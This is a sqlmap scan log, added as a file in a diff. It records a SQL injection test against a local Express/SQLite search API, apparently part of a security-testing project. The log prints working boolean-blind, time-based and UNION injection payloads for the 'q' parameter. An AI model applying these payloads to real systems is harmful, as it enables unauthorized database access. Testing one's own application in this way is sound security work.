@@ -1,0 +1,68 @@
+        ___
+       __H__
+ ___ ___[(]_____ ___ ___  {1.9.10.4#dev}
+|_ -| . ["]     | .'| . |
+|___|_  [)]_|_|_|__,|  _|
+      |_|V...       |_|   https://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+[*] starting @ 18:56:20 /2025-10-19/
+
+[18:56:20] [INFO] fetched random HTTP User-Agent header value 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/135.0.0.0 Safari/537.36 Edg/135.0.0.0' from file 'C:\Users\ismai\Masa�st�\webguard\backend\sqli-project\sqlmap\data\txt\user-agents.txt'
+[1/1] URL:
+GET http://127.0.0.1:4000/api/search?q=test
+do you want to test this URL? [Y/n/q]
+> Y
+[18:56:21] [INFO] testing URL 'http://127.0.0.1:4000/api/search?q=test'
+[18:56:21] [INFO] flushing session file
+[18:56:21] [INFO] using 'C:\Users\ismai\AppData\Local\sqlmap\output\results-10192025_0656pm.csv' as the CSV results file in multiple targets mode
+[18:56:21] [INFO] testing connection to the target URL
+[18:56:21] [INFO] checking if the target is protected by some kind of WAF/IPS
+[18:56:21] [INFO] testing if the target URL content is stable
+[18:56:21] [INFO] target URL content is stable
+[18:56:21] [WARNING] heuristic (basic) test shows that GET parameter 'q' might not be injectable
+[18:56:21] [INFO] testing for SQL injection on GET parameter 'q'
+[18:56:21] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause'
+[18:56:21] [INFO] GET parameter 'q' appears to be 'AND boolean-based blind - WHERE or HAVING clause' injectable 
+[18:56:22] [INFO] heuristic (extended) test shows that the back-end DBMS could be 'SQLite' 
+it looks like the back-end DBMS is 'SQLite'. Do you want to skip test payloads specific for other DBMSes? [Y/n] Y
+for the remaining tests, do you want to include all tests for 'SQLite' extending provided level (4) and risk (2) values? [Y/n] Y
+[18:56:22] [INFO] testing 'Generic inline queries'
+[18:56:22] [INFO] testing 'SQLite inline queries'
+[18:56:22] [INFO] testing 'SQLite > 2.0 stacked queries (heavy query - comment)'
+[18:56:22] [INFO] testing 'SQLite > 2.0 stacked queries (heavy query)'
+[18:56:22] [INFO] testing 'SQLite > 2.0 AND time-based blind (heavy query)'
+[18:56:27] [INFO] GET parameter 'q' appears to be 'SQLite > 2.0 AND time-based blind (heavy query)' injectable 
+[18:56:27] [INFO] testing 'Generic UNION query (NULL) - 1 to 20 columns'
+[18:56:27] [INFO] automatically extending ranges for UNION query injection technique tests as there is at least one other (potential) technique found
+[18:56:27] [INFO] 'ORDER BY' technique appears to be usable. This should reduce the time needed to find the right number of query columns. Automatically extending the range for current UNION query injection technique test
+[18:56:28] [INFO] target URL appears to have 3 columns in query
+[18:56:28] [INFO] GET parameter 'q' is 'Generic UNION query (NULL) - 1 to 20 columns' injectable
+GET parameter 'q' is vulnerable. Do you want to keep testing the others (if any)? [y/N] N
+sqlmap identified the following injection point(s) with a total of 64 HTTP(s) requests:
+---
+Parameter: q (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: q=test%' AND 7004=7004 AND 'KWOY%'='KWOY
+
+    Type: time-based blind
+    Title: SQLite > 2.0 AND time-based blind (heavy query)
+    Payload: q=test%' AND 6446=LIKE(CHAR(65,66,67,68,69,70,71),UPPER(HEX(RANDOMBLOB(500000000/2)))) AND 'xlse%'='xlse
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 3 columns
+    Payload: q=test%' UNION ALL SELECT NULL,NULL,CHAR(113,118,112,106,113)||CHAR(101,119,105,67,68,68,83,107,105,65,84,84,85,90,122,104,111,98,72,100,104,103,73,82,116,115,66,110,72,110,103,117,88,90,101,112,84,72,73,101)||CHAR(113,118,120,113,113)-- SzyJ
+---
+do you want to exploit this SQL injection? [Y/n] Y
+[18:56:28] [INFO] the back-end DBMS is SQLite
+web application technology: Express
+back-end DBMS: SQLite
+[18:56:28] [WARNING] HTTP error codes detected during run:
+500 (Internal Server Error) - 45 times
+[18:56:28] [INFO] you can find results of scanning in multiple targets mode inside the CSV file 'C:\Users\ismai\AppData\Local\sqlmap\output\results-10192025_0656pm.csv'
+
+[*] ending @ 18:56:28 /2025-10-19/
+
+
